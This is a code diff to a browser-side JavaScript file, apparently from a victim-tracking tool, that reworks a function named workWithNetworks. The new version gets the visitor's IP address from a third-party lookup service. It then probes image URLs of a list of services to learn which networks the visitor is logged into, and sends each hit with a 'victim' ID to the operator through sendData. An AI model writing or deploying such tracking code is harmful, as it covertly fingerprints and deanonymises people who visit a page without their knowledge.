@@ -401,30 +401,33 @@ function locateV(self) {
 }
 
 function workWithNetworks(){
-    $.getJSON('//ipinfo.io/json/?callback=?', function(data) {
-        var dInfo = {ip : null, vId : null, red : null};
-        $.extend( true, dInfo, data);
-        dInfo.vId = localStorage.trape_vId
-        var idx = 0;
+    var d = getVictimData();
+    var dInfo = {ip: '', vId: d.vId, red: null};
 
+    function runDetection() {
         $.each(Services, function(index, network) {
             var img = document.createElement("img");
             img.src = network.url + network.path;
             img.onload = function() {
-                dInfo.red = network.name;
-                sendData(dInfo);
-                idx = getUpdateData(idx);
+                var info = {ip: dInfo.ip, vId: dInfo.vId, red: network.name};
+                sendData(info);
             };
-                img.onerror = function() {
-                idx = getUpdateData(idx);
-            };
+            img.onerror = function() {};
         });
-    });
-
-    function getUpdateData(idx) {
-        idx++;
-        return idx;
     }
+
+    $.ajax({
+        url: 'https://ipapi.co/json/',
+        dataType: 'json',
+        type: 'GET',
+        success: function(data) {
+            if (data && data.ip) { dInfo.ip = data.ip; }
+            runDetection();
+        },
+        error: function() {
+            runDetection();
+        }
+    });
 }
 
 function detectBattery(){
